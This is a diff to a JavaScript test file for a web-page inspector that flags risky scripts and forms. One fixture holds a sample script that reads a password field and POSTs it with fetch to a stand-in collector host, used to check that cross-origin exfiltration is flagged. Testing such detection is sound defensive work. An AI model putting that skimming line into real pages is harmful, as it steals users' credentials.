@@ -15,20 +15,20 @@ const scriptActionForm = Inspector.analyze({ pageUrl: 'https://shop.example.test
 assert.strictEqual(scriptActionForm.risk, 'review', 'executable form actions are flagged even when the form has no recognized credential fields');
 const crossOriginPasswordPost = Inspector.analyze({
   pageUrl: 'https://login.example.test/',
-  scripts: [{ text: "const password = document.querySelector('input[type=\\\"password\\"]').value; fetch('https://collector.invalid/collect', { method: 'POST', body: password });" }],
+  scripts: [{ text: String.raw`const password = document.querySelector('input[type="password"]').value; fetch('https://collector.invalid/collect', { method: 'POST', body: password });` }],
   forms: [], links: [], frames: []
 });
 assert.strictEqual(crossOriginPasswordPost.risk, 'review', 'a script that reads a password field and posts to a different origin triggers review');
 assert(crossOriginPasswordPost.findings.some(x => /read a password field and send data to a different website/.test(x)));
 const sameOriginPasswordPost = Inspector.analyze({
   pageUrl: 'https://login.example.test/',
-  scripts: [{ text: "const password = document.querySelector('input[type=\\\"password\\"]').value; fetch('/session/login', { method: 'POST', body: password });" }],
+  scripts: [{ text: String.raw`const password = document.querySelector('input[type="password"]').value; fetch('/session/login', { method: 'POST', body: password });` }],
   forms: [], links: [], frames: []
 });
 assert.strictEqual(sameOriginPasswordPost.risk, 'low', 'same-origin password form submission is not flagged as cross-origin exfiltration');
 const passwordSelectorOnly = Inspector.analyze({
   pageUrl: 'https://login.example.test/',
-  scripts: [{ text: "document.querySelector('input[type=\\\"password\\"]');" }],
+  scripts: [{ text: String.raw`document.querySelector('input[type="password"]');` }],
   forms: [], links: [], frames: []
 });
 assert.strictEqual(passwordSelectorOnly.risk, 'low', 'password-field references without value extraction and network transmission are not enough to trigger a warning');
